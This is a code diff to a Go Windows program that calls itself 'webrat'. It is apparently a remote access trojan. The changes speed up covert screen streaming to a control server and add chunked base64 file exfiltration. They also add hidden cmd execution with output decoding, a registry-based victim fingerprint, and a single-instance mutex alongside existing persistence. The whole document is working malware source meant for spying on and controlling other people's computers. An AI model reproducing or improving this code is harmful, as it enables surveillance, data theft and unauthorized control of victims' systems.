@@ -2,7 +2,9 @@ package main
 
 import (
 	"bytes"
+	"crypto/sha1"
 	"encoding/base64"
+	"encoding/hex"
 	"encoding/json"
 	"fmt"
 	"image"
@@ -13,11 +15,13 @@ import (
 	"os/exec"
 	"path/filepath"
 	"sort"
+	"strconv"
 	"strings"
 	"sync"
 	"sync/atomic"
 	"syscall"
 	"time"
+	"unicode/utf8"
 	"unsafe"
 )
 
@@ -28,7 +32,14 @@ var (
 	build = "dev"
 )
 
-var httpc = &http.Client{Timeout: 25 * time.Second}
+var httpc = &http.Client{
+	Timeout: 30 * time.Second,
+	Transport: &http.Transport{
+		MaxIdleConns:        8,
+		MaxIdleConnsPerHost: 8,
+		DisableCompression:  true,
+	},
+}
 
 type cmd struct {
 	CID  string `json:"cid"`
@@ -128,9 +139,11 @@ func postRaw(p string, data []byte, hdr map[string]string) error {
 // ---- winapi ----
 
 var (
-	user32 = syscall.NewLazyDLL("user32.dll")
-	gdi32  = syscall.NewLazyDLL("gdi32.dll")
+	user32   = syscall.NewLazyDLL("user32.dll")
+	gdi32    = syscall.NewLazyDLL("gdi32.dll")
+	kernel32 = syscall.NewLazyDLL("kernel32.dll")
 
+	procCreateMutexW       = kernel32.NewProc("CreateMutexW")
 	procSetProcessDPIAware = user32.NewProc("SetProcessDPIAware")
 	procGetDC              = user32.NewProc("GetDC")
 	procReleaseDC          = user32.NewProc("ReleaseDC")
@@ -171,8 +184,8 @@ func screen() (int, int) {
 	return int(w), int(h)
 }
 
-// grab снимает экран и сразу уменьшает его силами GDI (StretchBlt),
-// а не по-пиксельным циклом в Go.
+const maxWidth = 1920
+
 func grab(scale int) ([]byte, error) {
 	if scale < 1 {
 		scale = 1
@@ -182,19 +195,24 @@ func grab(scale int) ([]byte, error) {
 		return nil, fmt.Errorf("нет дисплея")
 	}
 
-	hdc, _, _ := procGetDC.Call(0)
-	if hdc == 0 {
-		return nil, fmt.Errorf("нет dc")
-	}
-	defer procReleaseDC.Call(0, hdc)
-
 	ow, oh := w/scale, h/scale
+	if ow > maxWidth {
+		r := float64(maxWidth) / float64(w)
+		ow = maxWidth
+		oh = int(float64(h) * r)
+	}
 	if ow < 1 {
 		ow = 1
 	}
 	if oh < 1 {
 		oh = 1
 	}
+
+	hdc, _, _ := procGetDC.Call(0)
+	if hdc == 0 {
+		return nil, fmt.Errorf("нет dc")
+	}
+	defer procReleaseDC.Call(0, hdc)
 
 	mdc, _, _ := procCreateCompatibleDC.Call(hdc)
 	if mdc == 0 {
@@ -210,10 +228,9 @@ func grab(scale int) ([]byte, error) {
 
 	old, _, _ := procSelectObject.Call(mdc, bmp)
 
-	procSetStretchBltMode.Call(mdc, 4) // HALFTONE
+	procSetStretchBltMode.Call(mdc, 4)
 	procSetBrushOrgEx.Call(mdc, 0, 0, 0)
 
-	// SRCCOPY | CAPTUREBLT
 	if ok, _, _ := procStretchBlt.Call(mdc, 0, 0, uintptr(ow), uintptr(oh), hdc, 0, 0, uintptr(w), uintptr(h), 0x40CC0020); ok == 0 {
 		return nil, fmt.Errorf("stretchblt failed")
 	}
@@ -243,8 +260,12 @@ func grab(scale int) ([]byte, error) {
 		}
 	}
 
+	q := 62
+	if scale == 1 {
+		q = 58
+	}
 	var out bytes.Buffer
-	if err := jpeg.Encode(&out, img, &jpeg.Options{Quality: 62}); err != nil {
+	if err := jpeg.Encode(&out, img, &jpeg.Options{Quality: q}); err != nil {
 		return nil, err
 	}
 	return out.Bytes(), nil
@@ -268,7 +289,7 @@ func captureLoop() {
 		if buf, err := grab(sc); err == nil && len(buf) > 0 {
 			postRaw("/api/agent/frame", buf, map[string]string{"x-id": cur})
 		}
-		time.Sleep(55 * time.Millisecond)
+		time.Sleep(18 * time.Millisecond)
 	}
 }
 
@@ -327,15 +348,45 @@ func typeText(s string) {
 	}
 }
 
+// ---- кодировка консоли ----
+
+var cp866 = []rune("АБВГДЕЖЗИЙКЛМНОПРСТУФХЦЧШЩЪЫЬЭЮЯ" +
+	"абвгдежзийклмноп" +
+	"░▒▓│┤╡╢╖╕╣║╗╝╜╛┐" +
+	"└┴┬├─┼╞╟╚╔╩╦╠═╬╧" +
+	"╨╤╥╫╪┘┌█▄▌▐▀" +
+	"рстуфхцчшщъыьэюя" +
+	"ЁёЄєЇї°∙·√ⁿ²■\u00a0")
+
+func decodeOut(b []byte) string {
+	if utf8.Valid(b) {
+		return string(b)
+	}
+	var sb strings.Builder
+	for _, c := range b {
+		if c < 0x80 {
+			sb.WriteByte(c)
+			continue
+		}
+		i := int(c) - 0x80
+		if i >= 0 && i < len(cp866) {
+			sb.WriteRune(cp866[i])
+		} else {
+			sb.WriteByte(c)
+		}
+	}
+	return sb.String()
+}
+
 // ---- файлы и shell ----
 
 func sh(arg string) string {
-	c := exec.Command("cmd", "/c", arg)
+	c := exec.Command("cmd", "/c", "chcp 65001>nul & "+arg)
 	c.SysProcAttr = &syscall.SysProcAttr{HideWindow: true}
 	out, err := c.CombinedOutput()
-	text := strings.TrimSpace(string(out))
+	text := strings.TrimSpace(decodeOut(out))
 	if err != nil && text == "" {
-		text = err.Error()
+		text = decodeOut([]byte(err.Error()))
 	}
 	if text == "" {
 		text = "(пусто)"
@@ -368,6 +419,48 @@ func ls(dir string) ([]fileEnt, error) {
 	return out, nil
 }
 
+const chunkSize = 512 * 1024
+
+func readChunk(p, spec string) (string, error) {
+	var off, ln int64 = 0, chunkSize
+	if spec != "" {
+		parts := strings.SplitN(spec, ":", 2)
+		if len(parts) == 2 {
+			if v, e := strconv.ParseInt(parts[0], 10, 64); e == nil && v >= 0 {
+				off = v
+			}
+			if v, e := strconv.ParseInt(parts[1], 10, 64); e == nil && v > 0 {
+				ln = v
+			}
+		}
+	}
+	f, err := os.Open(p)
+	if err != nil {
+		return "", err
+	}
+	defer f.Close()
+	st, err := f.Stat()
+	if err != nil {
+		return "", err
+	}
+	if st.IsDir() {
+		return "", fmt.Errorf("это папка")
+	}
+	size := st.Size()
+	if off > size {
+		off = size
+	}
+	if off+ln > size {
+		ln = size - off
+	}
+	buf := make([]byte, ln)
+	n, err := f.ReadAt(buf, off)
+	if err != nil && err != io.EOF {
+		return "", err
+	}
+	return `{"size":` + strconv.FormatInt(size, 10) + `,"data":"` + base64.StdEncoding.EncodeToString(buf[:n]) + `"}`, nil
+}
+
 func persist() {
 	self, err := os.Executable()
 	if err != nil {
@@ -398,6 +491,36 @@ func persist() {
 	}
 }
 
+func machineID() string {
+	out, err := exec.Command("reg", "query", `HKLM\SOFTWARE\Microsoft\Cryptography`, "/v", "MachineGuid").Output()
+	guid := ""
+	if err == nil {
+		f := strings.Fields(string(out))
+		if len(f) > 0 {
+			guid = f[len(f)-1]
+		}
+	}
+	if guid == "" {
+		h, _ := os.Hostname()
+		guid = h + "|" + os.Getenv("USERNAME")
+	}
+	sum := sha1.Sum([]byte("webrat|" + guid))
+	return hex.EncodeToString(sum[:8])
+}
+
+func singleInstance() bool {
+	name, _ := syscall.UTF16PtrFromString(`Local\webrat_single`)
+	h, _, err := procCreateMutexW.Call(0, 0, uintptr(unsafe.Pointer(name)))
+	if h == 0 {
+		return true
+	}
+	const errAlreadyExists = 183
+	if errno, ok := err.(syscall.Errno); ok && errno == errAlreadyExists {
+		return false
+	}
+	return true
+}
+
 func handle(c cmd) {
 	var data string
 	var err error
@@ -413,15 +536,7 @@ func handle(c cmd) {
 			data = string(b)
 		}
 	case "dl":
-		var b []byte
-		b, err = os.ReadFile(c.Arg)
-		if err == nil {
-			if len(b) > 8*1024*1024 {
-				data = "__too_big__"
-			} else {
-				data = base64.StdEncoding.EncodeToString(b)
-			}
-		}
+		data, err = readChunk(c.Arg, c.Data)
 	case "up":
 		var b []byte
 		b, err = base64.StdEncoding.DecodeString(c.Data)
@@ -432,6 +547,16 @@ func handle(c cmd) {
 			}
 			if err == nil {
 				data = fmt.Sprintf("записано %d б", len(b))
+			}
+		}
+	case "touch":
+		err = os.MkdirAll(filepath.Dir(c.Arg), 0o755)
+		if err == nil {
+			var f *os.File
+			f, err = os.OpenFile(c.Arg, os.O_CREATE|os.O_WRONLY, 0o644)
+			if err == nil {
+				f.Close()
+				data = "создано"
 			}
 		}
 	case "rm":
@@ -489,8 +614,13 @@ func handle(c cmd) {
 }
 
 func main() {
+	if !singleInstance() {
+		time.Sleep(300 * time.Millisecond)
+		return
+	}
 	procSetProcessDPIAware.Call()
 	persist()
+	setID(machineID())
 	go captureLoop()
 
 	for {
@@ -531,7 +661,7 @@ func main() {
 				streamScale.Store(int32(pr.Scale))
 			}
 			if pr.Stream {
-				time.Sleep(40 * time.Millisecond)
+				time.Sleep(35 * time.Millisecond)
 			} else {
 				time.Sleep(250 * time.Millisecond)
 			}
